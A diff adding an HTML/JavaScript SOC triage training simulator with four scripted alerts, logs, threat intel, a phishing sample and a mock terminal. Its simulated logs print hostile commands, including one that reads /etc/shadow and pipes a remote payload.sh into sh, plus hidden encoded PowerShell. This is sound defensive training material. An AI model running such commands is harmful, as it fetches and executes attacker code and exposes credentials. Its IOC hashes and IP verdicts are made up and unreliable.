@@ -1,0 +1,236 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>SEC-OPS OS v3.0 | Tier 1 SOC & Fraud Workstation</title>
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, monospace; }
+    body { background: radial-gradient(circle at top right, #16243d, #090d16 70%); color: #e2e8f0; height: 100vh; display: flex; flex-direction: column; overflow: hidden; }
+    .topbar { height: 38px; background: rgba(15, 23, 42, 0.96); border-bottom: 1px solid #1e293b; display: flex; align-items: center; justify-content: space-between; padding: 0 16px; font-size: 12px; }
+    .badge { background: #10b98122; color: #34d399; border: 1px solid #10b98155; padding: 2px 8px; border-radius: 4px; font-size: 11px; }
+    .desktop { flex: 1; display: grid; grid-template-columns: 118px 1fr; padding: 16px; gap: 16px; overflow: hidden; }
+    .icons { display: flex; flex-direction: column; gap: 10px; }
+    .icon-btn { background: transparent; border: 1px solid transparent; color: #cbd5e1; cursor: pointer; padding: 9px 6px; border-radius: 8px; text-align: center; font-size: 11.5px; transition: 0.15s; }
+    .icon-btn:hover, .icon-btn.active { background: rgba(56, 189, 248, 0.14); border-color: rgba(56, 189, 248, 0.45); color: #fff; }
+    .icon-emoji { font-size: 22px; display: block; margin-bottom: 4px; }
+    .window { background: #0f172a; border: 1px solid #334155; border-radius: 10px; box-shadow: 0 20px 50px rgba(0,0,0,0.6); display: flex; flex-direction: column; overflow: hidden; }
+    .window-header { background: #1e293b; padding: 10px 14px; display: flex; align-items: center; justify-content: space-between; border-bottom: 1px solid #334155; font-size: 13px; font-weight: 600; }
+    .dots { display: flex; gap: 6px; }
+    .dot { width: 10px; height: 10px; border-radius: 50%; }
+    .dot.red { background: #ef4444; } .dot.yellow { background: #f59e0b; } .dot.green { background: #22c55e; }
+    .window-body { padding: 18px; flex: 1; overflow-y: auto; }
+    .alert-card { background: #1e293b88; border: 1px solid #334155; border-radius: 8px; padding: 13px; margin-bottom: 10px; cursor: pointer; transition: 0.15s; }
+    .alert-card:hover { border-color: #38bdf8; background: #1e293b; }
+    .sev-high { color: #f87171; font-weight: bold; font-size: 11px; }
+    .sev-med { color: #fbbf24; font-weight: bold; font-size: 11px; }
+    .mitre-tag { background: #38bdf822; color: #7dd3fc; border: 1px solid #38bdf844; padding: 1px 6px; border-radius: 4px; font-size: 11px; margin-left: 6px; }
+    .sla-tag { background: #ef444422; color: #fca5a5; border: 1px solid #ef444455; padding: 1px 7px; border-radius: 4px; font-size: 11px; margin-left: 6px; font-weight: 600; }
+    .status-pill { font-size: 11px; padding: 2px 8px; border-radius: 4px; background: #334155; color: #e2e8f0; }
+    .grid-2 { display: grid; grid-template-columns: 1fr 1fr; gap: 12px; margin-top: 12px; }
+    .panel-box { background: #0b1222; border: 1px solid #334155; border-radius: 8px; padding: 12px 14px; }
+    .containment-badge { display: inline-block; font-size: 11px; padding: 2px 7px; border-radius: 4px; margin-left: 6px; background: #f59e0b22; border: 1px solid #f59e0b66; color: #fcd34d; }
+    .sop-item { display: flex; align-items: center; gap: 8px; font-size: 12px; color: #cbd5e1; margin-top: 6px; cursor: pointer; }
+    .log-box { background: #020617; border: 1px solid #1e293b; padding: 13px; border-radius: 6px; font-size: 12px; line-height: 1.6; color: #a5f3fc; white-space: pre-wrap; margin-top: 10px; }
+    .email-card { background: #020617; border: 1px solid #334155; border-radius: 8px; padding: 16px; margin-top: 12px; font-size: 13px; line-height: 1.6; }
+    .header-fail { color: #f87171; font-weight: bold; }
+    .feedback-box { margin-top: 12px; padding: 13px; border-radius: 6px; font-size: 13px; line-height: 1.5; }
+    .feedback-pass { background: #064e3b88; border: 1px solid #10b981; color: #a7f3d0; }
+    .feedback-fail { background: #7f1d1d88; border: 1px solid #ef4444; color: #fecaca; }
+    .btn { background: #0284c7; color: white; border: none; padding: 7px 12px; border-radius: 6px; cursor: pointer; font-size: 12px; font-weight: 600; margin-right: 6px; margin-top: 6px; }
+    .btn:hover { background: #0369a1; }
+    .btn-secondary { background: #334155; } .btn-secondary:hover { background: #475569; }
+    .btn-warn { background: #d97706; } .btn-warn:hover { background: #b45309; }
+    .btn-danger { background: #dc2626; } .btn-danger:hover { background: #b91c1c; }
+    .btn-success { background: #059669; } .btn-success:hover { background: #047857; }
+    input[type="text"], textarea { background: #020617; border: 1px solid #334155; color: #f8fafc; padding: 8px 12px; border-radius: 6px; font-size: 12.5px; }
+    input[type="text"] { width: 320px; }
+    textarea { width: 100%; height: 56px; margin-top: 6px; resize: vertical; }
+    table { width: 100%; border-collapse: collapse; margin-top: 10px; font-size: 12px; }
+    th, td { text-align: left; padding: 8px 10px; border-bottom: 1px solid #1e293b; }
+    th { color: #94a3b8; background: #0b1222; }
+    .taskbar { height: 36px; background: #090d16; border-top: 1px solid #1e293b; display: flex; align-items: center; justify-content: space-between; padding: 0 16px; font-size: 11px; color: #94a3b8; }
+  </style>
+</head>
+<body>
+  <div class="topbar">
+    <div><strong>SEC-OPS OS v3.0</strong> — Enterprise Tier 1 SOC & Fraud Workstation</div>
+    <div><span class="badge">● SIEM LIVE</span> &nbsp; UTC: <strong id="utc-clock">--:--:--</strong> &nbsp;|&nbsp; Shift Score: <strong id="score">0 / 4</strong></div>
+  </div>
+  <div class="desktop">
+    <div class="icons">
+      <button class="icon-btn active" id="nav-alerts" onclick="switchView('alerts')"><span class="icon-emoji">🚨</span>Alert Queue</button>
+      <button class="icon-btn" id="nav-logs" onclick="switchView('logs')"><span class="icon-emoji">📜</span>System Logs</button>
+      <button class="icon-btn" id="nav-intel" onclick="switchView('intel')"><span class="icon-emoji">🔍</span>Threat Intel</button>
+      <button class="icon-btn" id="nav-assets" onclick="switchView('assets')"><span class="icon-emoji">🗂️</span>Asset & IAM</button>
+      <button class="icon-btn" id="nav-phish" onclick="switchView('phishing')"><span class="icon-emoji">📧</span>Phish Inbox</button>
+      <button class="icon-btn" id="nav-term" onclick="switchView('terminal')"><span class="icon-emoji">💻</span>CLI Terminal</button>
+    </div>
+    <div class="window">
+      <div class="window-header">
+        <div class="dots"><span class="dot red"></span><span class="dot yellow"></span><span class="dot green"></span></div>
+        <span id="window-title">SIEM Alert Queue (4 Open)</span>
+        <span>Host: WORKSTATION-01</span>
+      </div>
+      <div class="window-body" id="workspace"></div>
+    </div>
+  </div>
+  <div class="taskbar">
+    <span>Built by Nastacia Sims | Interactive SOC Triage, Sandbox & Containment Workstation</span>
+    <span>Workflow: Verify IAM/Asset Context → Correlate Logs & Sandbox → Contain → Escalate/Close</span>
+  </div>
+  <script>
+    const initialAlerts = () => ([
+      {
+        id: "ALT-101", severity: "HIGH", slaSeconds: 900, mitre: "T1110 - Brute Force",
+        title: "Multiple Failed SSH Logins Followed by Success",
+        host: "prod-web-02", ip: "185.220.101.44", iocHash: "e3b0c44298fc1c149afbf4c8996fb924",
+        user: "deploy_admin", time: "07:14:22 UTC",
+        summary: "42 failed SSH password attempts in 60 seconds followed by an accepted session from external IP 185.220.101.44.",
+        sop: ["Verify IP reputation & Tor/proxy status in Threat Intel", "Confirm post-auth shell activity in System Logs or CLI", "Isolate host & block external IP before Tier 2 escalation"],
+        sopChecked: [false, false, false], correctAction: "escalate",
+        explanation: "TRUE POSITIVE: 185.220.101.44 is a Tor Exit Node (98% abuse), deploy_admin dumped /etc/shadow, and payload.sh matched a known Linux reverse-shell hash.",
+        status: "OPEN", userCorrect: null, analystNote: "", hostIsolated: false, ipBlocked: false
+      },
+      {
+        id: "ALT-102", severity: "HIGH", slaSeconds: 840, mitre: "T1059.001 - PowerShell",
+        title: "Encoded PowerShell Execution Detected",
+        host: "FINANCE-LAPTOP-09", ip: "91.214.124.88", iocHash: "9f86d081884c7d659a2feaa0c55ad015",
+        user: "m.carter", time: "07:21:05 UTC",
+        summary: "WINWORD.EXE spawned powershell.exe -enc to download a remote payload from 91.214.124.88.",
+        sop: ["Check user role & endpoint criticality in Asset & IAM", "Detonate payload SHA-256 hash & check C2 IP in Threat Intel", "Isolate endpoint & block C2 IP to halt data exfiltration"],
+        sopChecked: [false, false, false], correctAction: "escalate",
+        explanation: "TRUE POSITIVE: Senior Financial Analyst endpoint compromised via macro payload (9f86d081...) beaconing 842 KB to a bulletproof C2 server.",
+        status: "OPEN", userCorrect: null, analystNote: "", hostIsolated: false, ipBlocked: false
+      },
+      {
+        id: "ALT-103", severity: "MEDIUM", slaSeconds: 2700, mitre: "T1078 - Valid Accounts",
+        title: "Unusual Impossible Travel / New ASN Login",
+        host: "okta-sso-portal", ip: "104.28.212.15", iocHash: "N/A",
+        user: "s.jenkins", time: "07:29:40 UTC",
+        summary: "User s.jenkins authenticated from a new cloud ASN (104.28.212.15) 15 minutes after corporate office login.",
+        sop: ["Check ASN ownership in Threat Intel (Corporate VPN vs external)", "Verify user travel/remote status in Asset & IAM", "Confirm MFA push & managed device posture in System Logs"],
+        sopChecked: [false, false, false], correctAction: "close",
+        explanation: "FALSE POSITIVE: 104.28.212.15 is Cloudflare WARP Corporate VPN (0% abuse), and s.jenkins is a remote Cloud Engineer with verified MFA and managed MacBook posture.",
+        status: "OPEN", userCorrect: null, analystNote: "", hostIsolated: false, ipBlocked: false
+      },
+      {
+        id: "ALT-104", severity: "HIGH", slaSeconds: 780, mitre: "T1566.002 - Spearphishing Link",
+        title: "Reported Credential Harvesting Email & OAuth Token Grant",
+        host: "HR-WORKSTATION-04", ip: "172.67.188.91", iocHash: "https://micros0ft-verify.com/oauth2/authorize",
+        user: "d.alvarez", time: "07:36:12 UTC",
+        summary: "User d.alvarez reported a payroll password reset email and clicked the embedded link before alerting SOC.",
+        sop: ["Inspect email SPF/DKIM/DMARC headers in Phish Inbox", "Scan phishing URL & sender IP in Threat Intel Sandbox", "Check Azure AD audit logs for rogue OAuth token grants"],
+        sopChecked: [false, false, false], correctAction: "escalate",
+        explanation: "TRUE POSITIVE (ATO / PHISHING): SPF failed on lookalike domain micros0ft-verify.com, sandbox confirmed credential harvester, and rogue app PayrollSync_Reader gained Mail.Read.",
+        status: "OPEN", userCorrect: null, analystNote: "", hostIsolated: false, ipBlocked: false
+      }
+    ]);
+
+    let alerts = initialAlerts();
+    let logFilter = "";
+    let termHistory = ["SEC-OPS CLI v3.0 — Type 'help' for available triage commands.", ""];
+
+    const assetDirectory = [
+      { asset: "prod-web-02", type: "Linux Web Server (Ubuntu 24.04)", criticality: "TIER-1 CRITICAL", owner: "deploy_admin (Service Acct)", dept: "Platform Ops", posture: "Managed / Production" },
+      { asset: "FINANCE-LAPTOP-09", type: "Windows 11 Enterprise", criticality: "HIGH (Finance)", owner: "m.carter (Sr. Financial Analyst)", dept: "Corporate Finance", posture: "EDR Active / Encrypted" },
+      { asset: "okta-sso-portal", type: "Cloud Identity Provider", criticality: "TIER-1 CRITICAL", owner: "s.jenkins (Staff Cloud Engineer)", dept: "Infrastructure", posture: "Managed MacBook + WARP VPN" },
+      { asset: "HR-WORKSTATION-04", type: "Windows 11 Enterprise", criticality: "HIGH (PII / Payroll)", owner: "d.alvarez (HR Payroll Specialist)", dept: "People & Payroll", posture: "EDR Active / M365 E5" }
+    ];
+
+    const rawLogs = [
+      "[07:10:02] core-fw-01 info: Routine heartbeat check passed on internal VLAN 10",
+      "[07:13:40] prod-web-02 sshd: Failed password for deploy_admin from 185.220.101.44 port 51922 (x42)",
+      "[07:14:22] prod-web-02 sshd: Accepted password for deploy_admin from 185.220.101.44 port 51922",
+      "[07:14:29] prod-web-02 bash: deploy_admin ran 'cat /etc/shadow && curl http://185.220.101.44/payload.sh | sh'",
+      "[07:18:11] backup-srv-01 cron: Daily snapshot completed (0 errors)",
+      "[07:21:05] FINANCE-LAPTOP-09 sysmon: Parent: WINWORD.EXE -> Child: powershell.exe -NoP -W Hidden -enc SQBFAFgA...",
+      "[07:21:07] FINANCE-LAPTOP-09 netflow: Outbound TCP 443 connection to 91.214.124.88 (842 KB transferred)",
+      "[07:25:44] dns-resolver-02 info: Cache flush triggered by scheduled maintenance",
+      "[07:29:40] okta-sso-portal auth: User s.jenkins MFA Verified (Push Approved) from 104.28.212.15",
+      "[07:29:41] okta-sso-portal note: Device posture check PASSED — Corporate Managed MacBook + Cloudflare WARP",
+      "[07:36:12] proxy-gw-01 http: HR-WORKSTATION-04 (d.alvarez) POST https://micros0ft-verify.com/oauth2/authorize (172.67.188.91)",
+      "[07:36:19] azure-ad-audit warn: New third-party OAuth app 'PayrollSync_Reader' granted Mail.Read for d.alvarez"
+    ];
+
+    const intelDatabase = {
+      "185.220.101.44": { type: "IP Address", score: 98, verdict: "MALICIOUS", detail: "Tor Exit Node / Zwiebelfreunde (DE) — 1,420 abuse reports" },
+      "91.214.124.88": { type: "IP Address", score: 92, verdict: "MALICIOUS", detail: "Bulletproof Hosting Ltd (RU) — Known Cobalt Strike / C2 infrastructure" },
+      "104.28.212.15": { type: "IP Address", score: 0, verdict: "CLEAN", detail: "Cloudflare WARP Corporate VPN Gateway (US) — Authorized corporate egress" },
+      "172.67.188.91": { type: "IP Address", score: 89, verdict: "MALICIOUS", detail: "Reverse-Proxy Phishing Infrastructure (NL) — Hosting spoofed M365 login" },
+      "e3b0c44298fc1c149afbf4c8996fb924": { type: "SHA-256 File Hash (payload.sh)", score: 96, verdict: "MALICIOUS", detail: "Linux ELF/Shell Dropper — Establishes reverse TCP shell & harvests /etc/shadow" },
+      "9f86d081884c7d659a2feaa0c55ad015": { type: "SHA-256 File Hash (Invoice_Q4.docm)", score: 94, verdict: "MALICIOUS", detail: "Sandbox Detonation: Spawns hidden PowerShell, writes HKCU Run key, beacons to 91.214.124.88" },
+      "https://micros0ft-verify.com/oauth2/authorize": { type: "URL Sandbox Detonation", score: 95, verdict: "PHISHING / ATO", detail: "Typosquatted domain registered 14 hours ago; requests OAuth Mail.Read consent" }
+    };
+    function formatSla(sec) {
+      if (sec <= 0) return "SLA BREACHED";
+      return `${String(Math.floor(sec / 60)).padStart(2, '0')}:${String(sec % 60).padStart(2, '0')}`;
+    }
+    setInterval(() => {
+      document.getElementById('utc-clock').textContent = new Date().toISOString().slice(11, 19);
+      alerts.forEach(a => {
+        if (a.status === 'OPEN' && a.slaSeconds > 0) a.slaSeconds--;
+        const el = document.getElementById(`sla-${a.id}`);
+        if (el) el.textContent = a.status === 'OPEN' ? `SLA ${formatSla(a.slaSeconds)}` : 'SLA MET';
+      });
+    }, 1000);
+    function updateScore() { document.getElementById('score').textContent = `${alerts.filter(a => a.userCorrect === true).length} / ${alerts.length}`; }
+    function setActiveNav(id) { document.querySelectorAll('.icon-btn').forEach(b => b.classList.remove('active')); const t = document.getElementById(id); if (t) t.classList.add('active'); }
+    function resetShift() { alerts = initialAlerts(); logFilter = ""; updateScore(); switchView('alerts'); }
+    function toggleSop(id, idx) { const a = alerts.find(x => x.id === id); const n = document.getElementById('analyst-note'); if (n) a.analystNote = n.value; a.sopChecked[idx] = !a.sopChecked[idx]; switchView('detail', id); }
+    function toggleContainment(id, type) { const a = alerts.find(x => x.id === id); const n = document.getElementById('analyst-note'); if (n) a.analystNote = n.value; if (type === 'host') a.hostIsolated = !a.hostIsolated; if (type === 'ip') a.ipBlocked = !a.ipBlocked; switchView('detail', id); }
+    function resolveAlert(id, decision) { const a = alerts.find(x => x.id === id); const n = document.getElementById('analyst-note'); if (n) a.analystNote = n.value.trim(); a.status = decision === 'escalate' ? 'ESCALATED' : 'CLOSED (BENIGN)'; a.userCorrect = (decision === a.correctAction); updateScore(); switchView('detail', id); }
+    function downloadReport() {
+      const lines = ["SOC TIER 1 & FRAUD SHIFT HANDOVER REPORT", `Generated (UTC): ${new Date().toISOString()}`, `Final Shift Score: ${alerts.filter(a => a.userCorrect === true).length} / ${alerts.length}`, "==========================================",
+        ...alerts.map(a => {
+          const act = []; if (a.hostIsolated) act.push(`Isolated Host (${a.host})`); if (a.ipBlocked) act.push(`Blocked IP (${a.ip})`);
+          return `${a.id} [${a.mitre}] | ${a.title}\n  Host: ${a.host} | User: ${a.user} | Source IP: ${a.ip}\n  Disposition: ${a.status} (${a.userCorrect === null ? 'Unreviewed' : (a.userCorrect ? 'CORRECT' : 'INCORRECT')})\n  SOP Steps Verified: ${a.sopChecked.filter(Boolean).length} / ${a.sop.length}\n  Containment: ${act.length ? act.join(", ") : "None"}\n  Analyst Note: ${a.analystNote || 'None'}\n  Finding: ${a.explanation}\n`;
+        })];
+      const link = document.createElement("a"); link.href = URL.createObjectURL(new Blob([lines.join("\n")], { type: "text/plain" })); link.download = "soc_shift_report.txt"; link.click();
+    }
+    function runCliCommand() {
+      const raw = document.getElementById('cli-input').value.trim(); if (!raw) return;
+      for (const cmd of raw.split(/[,;]+/).map(c => c.trim()).filter(Boolean)) {
+        termHistory.push(`analyst@sec-ops:~$ ${cmd}`); const lower = cmd.toLowerCase();
+        if (lower === 'help') termHistory.push("Commands: whois <IP>, netstat, ps, clear");
+        else if (lower.startsWith('whois ')) { const ip = cmd.split(/\s+/)[1]; const info = intelDatabase[ip]; termHistory.push(info ? `Target: ${ip} | Verdict: ${info.verdict} (${info.score}%) | ${info.detail}` : `No WHOIS record for '${ip}'.`); }
+        else if (lower === 'netstat') termHistory.push("TCP 10.0.14.22:51922 -> 185.220.101.44:22 ESTABLISHED (prod-web-02)\nTCP 10.0.88.19:49811 -> 91.214.124.88:443 ESTABLISHED (FINANCE-LAPTOP-09)\nTCP 10.0.41.18:54019 -> 172.67.188.91:443 ESTABLISHED (HR-WORKSTATION-04)");
+        else if (lower === 'ps') termHistory.push("4102 prod-web-02 deploy_admin /bin/sh -c curl http://185.220.101.44/payload.sh\n8821 FINANCE-LAPTOP-09 m.carter powershell.exe -NoP -W Hidden -enc SQBFAFgA...");
+        else if (lower === 'clear') { termHistory = []; break; }
+        else termHistory.push(`Command not found: ${cmd}. Type 'help'.`);
+        termHistory.push("");
+      }
+      switchView('terminal');
+    }
+    function filterLogs(val) { logFilter = val; const box = document.getElementById('filtered-logs'); if (!box) return; const q = logFilter.trim().toLowerCase(); const m = q ? rawLogs.filter(l => l.toLowerCase().includes(q)) : rawLogs; box.textContent = m.length ? m.join("\n") : `No log events matching "${logFilter}".`; }
+    function quickIntel(ioc) { switchView('intel'); document.getElementById('ioc-input').value = ioc; runIntel(); }
+    function runIntel() { const ioc = document.getElementById('ioc-input').value.trim(); const box = document.getElementById('intel-result'); box.style.display = 'block'; const d = intelDatabase[ioc]; box.textContent = d ? `Target IOC:    ${ioc}\nArtifact Type: ${d.type}\nVerdict:       ${d.verdict} (${d.score}% Confidence)\nAnalysis:      ${d.detail}` : `Target IOC: ${ioc}\nVerdict: UNKNOWN / NOT IN SANDBOX FEED`; }
+    function switchView(view, selectedId = null) {
+      const ws = document.getElementById('workspace'), title = document.getElementById('window-title');
+      if (view === 'alerts') {
+        setActiveNav('nav-alerts'); title.textContent = `SIEM Alert Queue (${alerts.filter(a => a.status === 'OPEN').length} Open)`;
+        ws.innerHTML = `<div style="display:flex; justify-content:space-between; align-items:center; margin-bottom:12px;"><h3>Incoming Security Alerts & SLA Queue</h3><div><button class="btn btn-secondary" style="margin-top:0;" onclick="resetShift()">↻ Reset Shift</button><button class="btn" style="margin-top:0;" onclick="downloadReport()">⬇ Download Shift Report</button></div></div>` + alerts.map(a => `<div class="alert-card" onclick="switchView('detail', '${a.id}')"><div style="display:flex; justify-content:space-between; align-items:center;"><div><span class="${a.severity === 'HIGH' ? 'sev-high' : 'sev-med'}">[${a.severity}] ${a.id}</span><span class="mitre-tag">${a.mitre}</span><span class="sla-tag" id="sla-${a.id}">${a.status === 'OPEN' ? 'SLA ' + formatSla(a.slaSeconds) : 'SLA MET'}</span>${a.hostIsolated ? '<span class="containment-badge">🔒 HOST ISOLATED</span>' : ''}${a.ipBlocked ? '<span class="containment-badge">🛡️ IP BLOCKED</span>' : ''}</div><span class="status-pill">${a.status}</span></div><div style="font-weight:600; margin:6px 0;">${a.title}</div><div style="font-size:12px; color:#94a3b8;">Host: ${a.host} | User: ${a.user} | Source IP: <code>${a.ip}</code></div></div>`).join('');
+      } else if (view === 'detail') {
+        const a = alerts.find(x => x.id === selectedId), assetInfo = assetDirectory.find(x => x.asset === a.host); title.textContent = `Investigating ${a.id} — ${a.host}`;
+        ws.innerHTML = `<div style="display:flex; justify-content:space-between; align-items:center;"><button class="btn btn-secondary" style="margin-top:0;" onclick="switchView('alerts')">← Back to Queue</button><span class="sla-tag" id="sla-${a.id}">${a.status === 'OPEN' ? 'SLA ' + formatSla(a.slaSeconds) : 'SLA MET'}</span></div><h3 style="margin-top:12px;">${a.id}: ${a.title} <span class="mitre-tag">${a.mitre}</span></h3><p style="margin-top:6px; color:#cbd5e1; font-size:13px;">${a.summary}</p><div class="log-box">Host:        ${a.host} (${assetInfo ? assetInfo.criticality : 'Standard'})\nUser Owner:  ${assetInfo ? assetInfo.owner : a.user}\nSource IP:   ${a.ip}\nArtifact:    ${a.iocHash}</div><div style="margin-top:8px;"><button class="btn" onclick="quickIntel('${a.ip}')">Scan IP (${a.ip})</button>${a.iocHash !== 'N/A' ? `<button class="btn" onclick="quickIntel('${a.iocHash}')">Detonate Hash / URL</button>` : ''}<button class="btn btn-secondary" onclick="switchView('logs')">Search System Logs</button>${a.id === 'ALT-104' ? `<button class="btn btn-secondary" onclick="switchView('phishing')">Inspect Reported Email</button>` : ''}<button class="btn btn-secondary" onclick="switchView('assets')">Asset & IAM Directory</button></div><div class="grid-2"><div class="panel-box"><strong style="font-size:12px;">Tier 1 SOP Playbook Checklist:</strong>${a.sop.map((step, i) => `<label class="sop-item"><input type="checkbox" ${a.sopChecked[i] ? 'checked' : ''} onchange="toggleSop('${a.id}', ${i})" /><span>${step}</span></label>`).join('')}</div><div class="panel-box"><strong style="font-size:12px;">Active Containment (EDR / Firewall):</strong><br/><button class="btn ${a.hostIsolated ? 'btn-warn' : 'btn-secondary'}" onclick="toggleContainment('${a.id}', 'host')">${a.hostIsolated ? `🔒 Host Isolated (${a.host})` : `🔒 Isolate Host (${a.host})`}</button><br/><button class="btn ${a.ipBlocked ? 'btn-warn' : 'btn-secondary'}" onclick="toggleContainment('${a.id}', 'ip')">${a.ipBlocked ? `🛡️ IP Blocked (${a.ip})` : `🛡️ Block IP at Firewall (${a.ip})`}</button></div></div><div style="margin-top:12px;"><strong style="font-size:12px;">Analyst Triage Notes (Saved to Shift Report):</strong><textarea id="analyst-note" placeholder="Document evidence, sandbox findings & containment actions...">${a.analystNote}</textarea><div><button class="btn btn-danger" onclick="resolveAlert('${a.id}', 'escalate')">🚨 Escalate to Tier 2 (Real Attack)</button><button class="btn btn-success" onclick="resolveAlert('${a.id}', 'close')">✅ Close Ticket (False Alarm)</button></div></div>${a.userCorrect !== null ? `<div class="feedback-box ${a.userCorrect ? 'feedback-pass' : 'feedback-fail'}"><strong>${a.userCorrect ? '✔ Correct Triage Call!' : '✘ Missed Call — Review Evidence:'}</strong><br/>${a.explanation}</div>` : ''}`;
+      } else if (view === 'logs') {
+        setActiveNav('nav-logs'); title.textContent = "SIEM Log Search — Splunk / Endpoint Telemetry";
+        ws.innerHTML = `<h3>Live SIEM Event Stream</h3><input type="text" id="log-search" value="${logFilter}" placeholder="e.g. 185.220.101.44, powershell, okta, oauth..." oninput="filterLogs(this.value)" /> <button class="btn btn-secondary" style="margin-top:0;" onclick="document.getElementById('log-search').value=''; filterLogs('');">Clear</button><div id="filtered-logs" class="log-box"></div>`; filterLogs(logFilter);
+      } else if (view === 'intel') {
+        setActiveNav('nav-intel'); title.textContent = "Threat Intel & Sandbox Detonation";
+        ws.innerHTML = `<h3>IP Reputation, File Hash & URL Sandbox</h3><input type="text" id="ioc-input" placeholder="Enter IP, SHA-256 hash, or URL..." /> <button class="btn" onclick="runIntel()">Analyze IOC</button><div style="margin-top:8px;"><button class="btn btn-secondary" onclick="quickIntel('185.220.101.44')">IP: 185.220.101.44</button><button class="btn btn-secondary" onclick="quickIntel('9f86d081884c7d659a2feaa0c55ad015')">Hash: Invoice_Q4.docm</button><button class="btn btn-secondary" onclick="quickIntel('104.28.212.15')">IP: 104.28.212.15</button><button class="btn btn-secondary" onclick="quickIntel('https://micros0ft-verify.com/oauth2/authorize')">URL: micros0ft-verify.com</button></div><div id="intel-result" class="log-box" style="display:none;"></div>`;
+      } else if (view === 'assets') {
+        setActiveNav('nav-assets'); title.textContent = "CMDB Asset Inventory & Identity Directory";
+        ws.innerHTML = `<h3>Enterprise Asset Criticality & User Directory</h3><table><thead><tr><th>Hostname / System</th><th>Platform</th><th>Criticality</th><th>Assigned User & Role</th><th>Posture</th></tr></thead><tbody>${assetDirectory.map(item => `<tr><td><strong>${item.asset}</strong></td><td>${item.type}</td><td><span class="${item.criticality.includes('TIER-1') ? 'sev-high' : 'sev-med'}">${item.criticality}</span></td><td>${item.owner} (${item.dept})</td><td>${item.posture}</td></tr>`).join('')}</tbody></table>`;
+      } else if (view === 'phishing') {
+        setActiveNav('nav-phish'); title.textContent = "Phishing Quarantine & Header Analyzer";
+        ws.innerHTML = `<h3>Reported Suspicious Email — Ticket ALT-104</h3><div class="email-card"><div><strong>From:</strong> Microsoft 365 Payroll Security &lt;security@micros0ft-verify.com&gt;</div><div><strong>To:</strong> d.alvarez@company-corp.com</div><div><strong>Subject:</strong> URGENT: Payroll Direct Deposit Verification Required Today</div><div><strong>Originating IP:</strong> <code>172.67.188.91</code> <button class="btn btn-secondary" style="margin-top:0; padding:3px 8px;" onclick="quickIntel('172.67.188.91')">Scan Sender IP</button></div><div style="margin-top:6px;"><strong>Auth Headers:</strong> <span class="header-fail">SPF: FAIL</span> | <span class="header-fail">DKIM: NONE</span> | <span class="header-fail">DMARC: FAIL</span></div><hr style="border-color:#1e293b; margin:12px 0;" /><p>"Attention Employee, your payroll banking token expires in 2 hours. Click below to re-authenticate your Microsoft SSO session and authorize PayrollSync_Reader."</p><div style="margin-top:10px; font-size:12px; color:#fbbf24;">Embedded Link: <code>https://micros0ft-verify.com/oauth2/authorize</code> <button class="btn btn-secondary" style="margin-top:0; padding:3px 8px;" onclick="quickIntel('https://micros0ft-verify.com/oauth2/authorize')">Detonate URL in Sandbox</button></div></div><button class="btn" onclick="switchView('detail', 'ALT-104')">Return to ALT-104</button>`;
+      } else if (view === 'terminal') {
+        setActiveNav('nav-term'); title.textContent = "Analyst CLI — bash (WORKSTATION-01)";
+        ws.innerHTML = `<h3>Endpoint Triage Terminal</h3><div class="log-box" style="min-height:220px; max-height:300px; overflow-y:auto;">${termHistory.join("\n")}</div><div style="margin-top:10px; display:flex; gap:8px;"><input type="text" id="cli-input" style="flex:1;" placeholder="Type 'help', 'whois 185.220.101.44', 'netstat', or 'ps'..." onkeydown="if(event.key==='Enter') runCliCommand()" /><button class="btn" style="margin-top:0;" onclick="runCliCommand()">Run</button></div>`;
+      }
+    }
+    switchView('alerts');
+  </script>
+</body>
+</html>
